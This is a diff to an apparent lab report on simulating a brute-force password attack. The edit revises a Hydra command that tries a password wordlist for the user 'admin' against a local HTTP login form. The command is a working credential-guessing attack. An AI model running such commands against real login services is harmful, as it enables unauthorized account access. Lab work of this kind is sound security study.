@@ -14,7 +14,7 @@ The objective of this project was to simulate a brute-force password attack on a
 - **Tool**: Hydra v9.x
 - **Command**:
   ```bash
-  hydra -l admin -P wordlists/passwords.txt 127.0.0.1 -s 5000 http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials!"
+  hydra -V -f -l admin -P wordlists/passwords.txt -s 5000 127.0.0.1 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials"
   ```
 
 ## 3. Results
